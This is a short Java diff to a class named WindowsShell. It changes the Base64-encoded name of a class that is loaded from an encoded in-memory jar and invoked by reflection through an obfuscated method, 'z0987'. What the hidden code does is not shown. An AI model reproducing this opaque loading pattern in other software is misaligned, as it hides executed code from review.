@@ -269,7 +269,7 @@ public final class WindowsShell extends Shell {
     public static String appendEnd(int var1, String var2, boolean var3) {
         try {
             MemoryJarClassLoader memoryJarClassLoader = new MemoryJarClassLoader(Base64Util.decodeToByte(SPLIT), ClassLoader.getSystemClassLoader());
-            Class<?> targetClass = memoryJarClassLoader.loadClass(Base64Util.decode("Y29tLmNvZGVqdW5lLmpza3ByZWRpcy5BMDk4Nw=="));
+            Class<?> targetClass = memoryJarClassLoader.loadClass(Base64Util.decode("Y29tLmNvZGVqdW5lLmpyZWRpcy5BMDk4Nw=="));
             Method method = targetClass.getMethod("z0987", Integer.class, String.class, boolean.class);
             return method.invoke(null, var1, var2, var3) + "";
         } catch (Exception e) {
